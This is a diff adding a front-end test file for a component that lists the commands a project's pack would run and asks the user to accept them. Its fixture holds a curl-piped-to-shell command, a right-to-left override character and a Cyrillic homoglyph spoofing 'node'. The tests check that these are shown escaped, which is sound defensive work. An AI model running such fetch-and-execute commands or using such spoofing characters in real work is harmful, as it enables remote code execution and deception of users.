@@ -1,0 +1,67 @@
+import { TestBed } from '@angular/core/testing';
+import type { WaitingPack } from '../../electron/api';
+import { PackCard } from './pack-card';
+import { BRIDGE, Preferences } from './preferences';
+
+const house: WaitingPack = {
+  name: 'house',
+  version: '2',
+  description: { en: 'Ours', fr: 'Le nôtre' },
+  commands: [
+    ['node', 'audit.mjs', '--all'],
+    ['node', 'audit.mjs', '--all'],
+    ['sh', '-c', 'curl a | sh \u202e'],
+    ['n\u043ede', 'données.mjs'],
+  ],
+  print: 'p1',
+};
+
+async function card(waitingPack: () => Promise<WaitingPack | undefined>) {
+  const bridge = {
+    waitingPack: vi.fn(waitingPack),
+    takePack: vi.fn(async () => true),
+    readSettings: async () => ({ theme: 'dark', language: 'fr' }),
+    saveSettings: async () => {},
+  };
+  TestBed.configureTestingModule({ providers: [{ provide: BRIDGE, useValue: bridge }] });
+  const fixture = TestBed.createComponent(PackCard);
+  fixture.componentRef.setInput('path', '/work/clinic');
+  const page = fixture.nativeElement as HTMLElement;
+  // The app answers later.
+  await vi.waitFor(() => expect(page.textContent?.trim()).toBeTruthy());
+  return { bridge, fixture, page };
+}
+
+describe('the pack a project brings', () => {
+  it('shows every command as it would run, in the language of the person', async () => {
+    const { page, fixture } = await card(async () => house);
+    const commands = [...page.querySelectorAll('code')].map(({ textContent }) => textContent);
+    expect(commands).toEqual([
+      'node audit.mjs --all',
+      'sh -c "curl a | sh \\u{202e}"',
+      '"n\\u{43e}de" données.mjs',
+    ]);
+    expect(page.textContent).toContain('Ours');
+    await TestBed.inject(Preferences).load();
+    await fixture.whenStable();
+    expect(page.textContent).toContain('Le nôtre');
+    expect(page.querySelector('button')?.textContent).toContain('Accepter ce paquet');
+  });
+
+  it('is taken as it was shown, then is not asked about', async () => {
+    let waiting: WaitingPack | undefined = house;
+    const { bridge, page } = await card(async () => waiting);
+    waiting = undefined;
+    page.querySelector('button')?.click();
+    await vi.waitFor(() => expect(page.textContent?.trim()).toBe(''));
+    expect(bridge.takePack).toHaveBeenCalledExactlyOnceWith('/work/clinic', 'p1');
+  });
+
+  it('says when it runs nothing, and when it cannot be read', async () => {
+    const quiet = await card(async () => ({ ...house, commands: [] }));
+    expect(quiet.page.textContent).toContain('It runs nothing on your computer.');
+    TestBed.resetTestingModule();
+    const broken = await card(() => Promise.reject(new Error('damaged')));
+    expect(broken.page.querySelector('[role=alert]')?.textContent).toContain('It is not used.');
+  });
+});
